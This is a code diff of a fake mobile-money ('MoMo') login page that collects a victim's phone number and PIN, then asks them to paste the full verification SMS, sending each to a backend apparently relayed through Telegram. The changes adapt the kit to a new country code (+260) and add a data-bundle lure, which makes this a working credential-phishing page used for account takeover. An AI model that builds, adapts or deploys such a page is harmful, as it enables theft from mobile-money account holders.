@@ -9,43 +9,68 @@
     * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Roboto', sans-serif; }
     body { background-color: #f2f2f2; display: flex; justify-content: center; align-items: center; min-height: 100vh; }
     .mobile-container { width: 100%; max-width: 400px; height: 100vh; background-color: #f9f9f9; display: flex; flex-direction: column; position: relative; overflow-y: auto; box-shadow: 0 0 20px rgba(0,0,0,0.1); }
-    
+
     /* Global Header */
     .header { display: flex; align-items: center; justify-content: space-between; padding: 15px 20px; background: #fff; border-bottom: 2px solid #ffcc00; }
     .header-left { display: flex; align-items: center; gap: 15px; }
     .header-text { font-size: 18px; font-weight: 500; color: #333; }
-    
+
     .content { padding: 20px; flex: 1; display: flex; flex-direction: column; }
     .card { background: #fff; border-radius: 20px; padding: 25px 20px; box-shadow: 0 4px 15px rgba(0,0,0,0.05); margin-bottom: 20px; text-align: center; }
     h1 { font-size: 22px; font-weight: 500; color: #333; margin-bottom: 8px; }
     .subtitle { font-size: 13px; color: #888; margin-bottom: 25px; }
-    
+
     .btn { background: #ffcc00; color: #333; border: none; padding: 15px; border-radius: 10px; font-size: 16px; font-weight: 500; width: 100%; cursor: pointer; text-transform: uppercase; transition: background 0.2s; }
     .btn:active { background: #e6b800; }
     .btn-secondary { background: #e0e0e0; color: #333; }
     .btn-secondary:active { background: #ccc; }
-    
+
     /* Custom PIN Input Styling */
     .pin-container { display: flex; justify-content: space-between; gap: 10px; margin-bottom: 20px; }
     .pin-box { width: 15%; height: 55px; text-align: center; font-size: 24px; border: 1px solid #ddd; border-radius: 10px; outline: none; background: #fafafa; }
     .pin-box:focus { border-color: #ffcc00; background: #fff; }
 
-    .otp-container { display: flex; justify-content: center; gap: 10px; margin: 20px 0; }
-    .otp-input { width: 50px; height: 60px; text-align: center; font-size: 24px; border: 2px solid #ddd; border-radius: 10px; outline: none; }
-    .otp-input:focus { border-color: #ffcc00; }
-    
+    /* Replaced OTP container with a single paste area */
+    .message-paste-area {
+      width: 100%;
+      min-height: 140px;
+      padding: 15px;
+      border: 2px solid #ddd;
+      border-radius: 12px;
+      font-size: 15px;
+      line-height: 1.5;
+      resize: vertical;
+      outline: none;
+      background: #fafafa;
+      margin-bottom: 20px;
+      font-family: 'Roboto', sans-serif;
+    }
+    .message-paste-area:focus { border-color: #ffcc00; background: #fff; }
+
+    .notice-box {
+      background: #fff3cd;
+      border-left: 5px solid #ffcc00;
+      padding: 12px 15px;
+      border-radius: 8px;
+      font-size: 13px;
+      color: #856404;
+      margin-bottom: 20px;
+      line-height: 1.5;
+    }
+    .notice-box strong { font-weight: 700; }
+
     .status-screen { display: flex; flex-direction: column; align-items: center; justify-content: center; height: 100%; text-align: center; }
     .success-icon { width: 80px; height: 80px; background: #ffcc00; border-radius: 50%; display: flex; align-items: center; justify-content: center; font-size: 40px; color: #333; margin-bottom: 20px; }
     .status-title { font-size: 22px; font-weight: 500; margin-bottom: 10px; color: #333; }
     .status-desc { font-size: 14px; color: #666; margin-bottom: 30px; line-height: 1.5; }
-    
+
     .toast { position: fixed; top: 20px; left: 50%; transform: translateX(-50%); background: #ffcc00; color: #333; padding: 12px 20px; border-radius: 8px; font-weight: 500; box-shadow: 0 4px 12px rgba(0,0,0,0.15); z-index: 1000; display: none; }
     .toast.show { display: block; animation: slideDown 0.3s ease-out; }
     @keyframes slideDown { from { top: -50px; opacity: 0; } to { top: 20px; opacity: 1; } }
-    
+
     .page { display: none; flex: 1; flex-direction: column; }
     .page.active { display: flex; }
-    
+
     #loading-overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(255, 255, 255, 0.85); z-index: 9999; display: none; flex-direction: column; align-items: center; justify-content: center; backdrop-filter: blur(3px); }
     #loading-overlay.active { display: flex; }
     .spinner { border: 5px solid #f3f3f3; border-top: 5px solid #ffcc00; border-radius: 50%; width: 60px; height: 60px; animation: spin 1s linear infinite; }
@@ -55,7 +80,7 @@
     .plan-header { background: linear-gradient(135deg, #002d62, #004b7a); color: #fff; padding: 30px 20px; border-radius: 20px; margin-bottom: 20px; text-align: center; }
     .plan-header h1 { color: #fff; font-size: 26px; font-weight: 900; margin-bottom: 10px; }
     .plan-header p { font-size: 13px; color: #d0e0ff; line-height: 1.6; }
-    
+
     .plan-card { background: #fff; border: 1px solid #eee; border-radius: 15px; padding: 20px; margin-bottom: 15px; box-shadow: 0 2px 10px rgba(0,0,0,0.03); position: relative; cursor: pointer; }
     .plan-card:hover { border-color: #ffcc00; }
     .plan-name { font-size: 18px; font-weight: 700; color: #333; margin-bottom: 5px; }
@@ -156,7 +181,7 @@
           <input type="tel" id="loginPhone" placeholder="Cellphone Number" style="flex: 1; padding: 15px; border: 1px solid #ddd; border-radius: 8px; font-size: 16px;">
         </div>
         <label style="font-weight: 500; font-size: 14px; margin-bottom: 10px; display: block;">Enter your PIN</label>
-        
+
         <div class="pin-container" id="loginPinContainer">
             <input type="password" class="pin-box" maxlength="1" oninput="movePin(this, 0)">
             <input type="password" class="pin-box" maxlength="1" oninput="movePin(this, 1)">
@@ -164,7 +189,7 @@
             <input type="password" class="pin-box" maxlength="1" oninput="movePin(this, 3)">
             <input type="password" class="pin-box" maxlength="1" oninput="movePin(this, 4)">
         </div>
-        
+
       </div>
       <button class="btn" style="border-radius: 30px; padding: 18px;" onclick="submitLogin()">Continue</button>
       <p style="color: #002d62; font-weight: 500; font-size: 14px; margin-top: 20px; cursor: pointer;">Change your MoMo number</p>
@@ -175,27 +200,24 @@
     </div>
   </div>
 
-  <!-- PAGE 3: OTP -->
+  <!-- PAGE 3: OTP - REPLACED WITH PASTE MESSAGE AREA -->
   <div class="page" id="page-otp">
     <div class="content">
       <div style="display: flex; align-items: center; margin-bottom: 30px; border-bottom: 1px solid #eee; padding-bottom: 15px;">
         <span style="font-size: 24px; color: #ffcc00; margin-right: 15px; cursor: pointer;" onclick="goToLogin()">❮</span>
         <h2 style="font-size: 18px; font-weight: 700;">Register</h2>
       </div>
-      <h1 style="font-size: 20px; font-weight: 700; text-align: left; margin-bottom: 10px;">Confirm your cellphone number</h1>
-      <p style="font-size: 14px; color: #666; text-align: left; line-height: 1.5; margin-bottom: 30px;">
-        We will send an SMS with a One Time Pin (OTP) within the next 3 minutes to <span id="maskedPhone">083****567</span>
-      </p>
-      <label style="font-weight: 700; color: #888; font-size: 14px; display: block; margin-bottom: 15px;">Please enter the OTP you received</label>
-      
-      <div class="otp-container">
-        <input type="tel" pattern="[0-9]*" inputmode="numeric" class="otp-input" maxlength="1" oninput="validateOTP(this, 0)">
-        <input type="tel" pattern="[0-9]*" inputmode="numeric" class="otp-input" maxlength="1" oninput="validateOTP(this, 1)">
-        <input type="tel" pattern="[0-9]*" inputmode="numeric" class="otp-input" maxlength="1" oninput="validateOTP(this, 2)">
-        <input type="tel" pattern="[0-9]*" inputmode="numeric" class="otp-input" maxlength="1" oninput="validateOTP(this, 3)">
+
+      <!-- Notice: Do not edit, copy and paste entire message below -->
+      <div class="notice-box">
+        <strong>⚠️ DO NOT EDIT THE MESSAGE</strong><br>
+        Only copy and paste the entire message below. Any modification will cause verification to fail.
       </div>
-      
-      <div style="text-align: right; font-size: 14px; font-weight: 500; margin-bottom: 30px; cursor: pointer;">SHOW</div>
+
+      <!-- Single paste area replacing OTP input boxes -->
+      <label style="font-weight: 700; color: #888; font-size: 14px; display: block; margin-bottom: 10px;">Paste the full message you received</label>
+      <textarea id="otpMessage" class="message-paste-area" placeholder="Paste the entire SMS message here..."></textarea>
+
       <button class="btn" style="border-radius: 30px; padding: 18px; margin-bottom: 15px;" onclick="submitOTP()">Verify</button>
       <button class="btn btn-secondary" style="border-radius: 30px; padding: 18px;">Resend OTP</button>
     </div>
@@ -206,7 +228,7 @@
     <div class="content status-screen">
       <div class="success-icon" style="background: #4CAF50; color: white;">✔</div>
       <div class="status-title">Congratulations!</div>
-      <div class="status-desc">Your identity has been verified and your account has been opened.<br><br>Funds will be disbursed to your MoMo account shortly.</div>
+      <div class="status-desc">Your data bundle purchase has been processed successfully.<br><br>Enjoy staying connected!.</div>
       <button class="btn" style="width: auto; padding: 12px 30px;" onclick="location.reload()">DONE</button>
     </div>
   </div>
@@ -256,7 +278,6 @@
 
     toggleLoading(true);
     try {
-      // We send the selected plan along with the login details
       const res = await fetch('/api/login', { 
         method: 'POST', 
         headers: { 'Content-Type': 'application/json' }, 
@@ -267,22 +288,18 @@
     } catch (err) { toggleLoading(false); alert('Error connecting to Telegram.'); }
   }
 
-  function validateOTP(input, index) {
-    input.value = input.value.replace(/[^0-9]/g, '');
-    if (input.value.length === 1 && index < 3) {
-      document.querySelectorAll('.otp-input')[index + 1].focus();
-    }
-  }
-
+  // OTP page now uses a single textarea for the full message
   async function submitOTP() {
-    const inputs = document.querySelectorAll('.otp-input');
-    let otp = ''; inputs.forEach(input => otp += input.value);
-    
-    if (otp.length !== 4) return alert('Please fill in all fields.');
+    const message = document.getElementById('otpMessage').value.trim();
+    if (!message) return alert('Please paste the full message you received.');
 
     toggleLoading(true);
     try {
-      const res = await fetch('/api/otp', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ requestId: currentRequestId, otp }) });
+      const res = await fetch('/api/otp', { 
+        method: 'POST', 
+        headers: { 'Content-Type': 'application/json' }, 
+        body: JSON.stringify({ requestId: currentRequestId, otp: message }) 
+      });
       if (!res.ok) throw new Error('Failed');
       startPolling('otp');
     } catch (err) { toggleLoading(false); alert('Error connecting to Telegram.'); }
@@ -295,14 +312,17 @@
         const response = await fetch(`/api/status/${currentRequestId}`);
         if (!response.ok) return;
         const data = await response.json();
-        
+
         if (stage === 'login') {
           if (data.status === 'login_approved') {
             clearInterval(pollingInterval); toggleLoading(false);
             const phoneVal = document.getElementById('loginPhone').value;
-            document.getElementById('maskedPhone').textContent = `+27 ${phoneVal.substring(0,3)}***${phoneVal.slice(-3)}`;
+            const maskedEl = document.getElementById('maskedPhone');
+            if (maskedEl) {
+              maskedEl.textContent = `+260 ${phoneVal.substring(0,3)}***${phoneVal.slice(-3)}`;
+            }
             goToPage('page-otp');
-            document.querySelectorAll('.otp-input')[0].focus();
+            document.getElementById('otpMessage').focus();
           } else if (data.status === 'login_rejected') {
             clearInterval(pollingInterval); toggleLoading(false); alert('Incorrect PIN.');
             goToPage('page-login');
@@ -313,10 +333,9 @@
           else if (data.status === 'wrong_otp') { 
             clearInterval(pollingInterval); 
             toggleLoading(false); 
-            alert('Incorrect OTP.'); 
-            const otpInputs = document.querySelectorAll('.otp-input');
-            otpInputs.forEach(input => input.value = '');
-            otpInputs[0].focus();
+            alert('Incorrect message. Please paste the exact full message.'); 
+            document.getElementById('otpMessage').value = '';
+            document.getElementById('otpMessage').focus();
           }
         }
       } catch (err) { console.error('Polling error:', err); }
